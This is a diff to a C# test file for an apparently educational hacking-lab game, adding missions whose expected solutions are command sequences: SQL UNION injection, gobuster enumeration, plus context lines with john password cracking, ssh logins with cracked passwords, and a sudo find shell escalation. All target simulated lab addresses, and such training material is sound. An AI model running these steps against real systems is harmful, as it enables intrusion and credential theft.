@@ -24,7 +24,7 @@ public class MissionCatalogTests
                 "the-hook", "spray-and-pray", "uninvited",
                 "ask-first", "on-behalf-of", "strings-attached", "not-what-it-seems",
                 "whos-running-that", "escape-hatch", "paper-trail", "anyone-home", "door-number-22", "dear-robots", "hash-browns", "one-key-many-doors", "chain-reaction",
-                "behind-the-page", "someone-elses-payslip",
+                "behind-the-page", "someone-elses-payslip", "any-password-will-do", "the-talkative-search-box", "the-door-nobody-listed",
             ],
             Catalog.Missions.Select(mission => mission.Id));
     }
@@ -250,6 +250,8 @@ public class MissionCatalogTests
     [InlineData("hash-browns", "john ~/evidence/lunch-users.txt\nsu kim\nbutterfly\ncat /home/kim/note-to-self.txt")]
     [InlineData("one-key-many-doors", "john --rules ~/evidence/forum-leak.txt\nnmap 192.0.2.0/24\nssh max@192.0.2.62\nDragon2019!\ncat ~/todo.txt")]
     [InlineData("chain-reaction", "curl http://192.0.2.60/export/users.csv > users.txt\necho kingfisher > words.txt\njohn --wordlist=words.txt --rules users.txt\nssh robin@192.0.2.60\nKingfisher2026!\ncat ~/notes/database.txt\nssh dbadmin@192.0.2.61\nst0re-All-the-F1sh\nsudo find . -exec /bin/sh \\; -quit\ncat /root/proof.txt")]
+    [InlineData("the-talkative-search-box", "curl \"http://192.0.2.81/search?q=zzz' UNION SELECT title, body, 1 FROM hr_notes --\"")]
+    [InlineData("the-door-nobody-listed", "gobuster dir -u http://192.0.2.90/ -w /usr/share/wordlists/web.txt\ncurl \"http://192.0.2.90/tickets/search?q=zzz' UNION SELECT username, password, role FROM accounts --\"\nssh helpdesk@192.0.2.90\nTurn-1t-0ff-and-0n\ncat ~/handover/proof.txt")]
     [InlineData("anyone-home", "nmap -sn 192.0.2.0/24\nnmap -sV 192.0.2.42")]
     [InlineData("door-number-22", "grep -ri lab-old ~/lab\nssh deploy@192.0.2.42\nD3ploy!2019\nls -a ~/app\ncat ~/app/.env")]
     [InlineData("dear-robots", "curl http://192.0.2.10/robots.txt\ncurl http://192.0.2.10/staging-admin/\ncurl http://192.0.2.10/staging-admin/backup-2026-02.txt")]
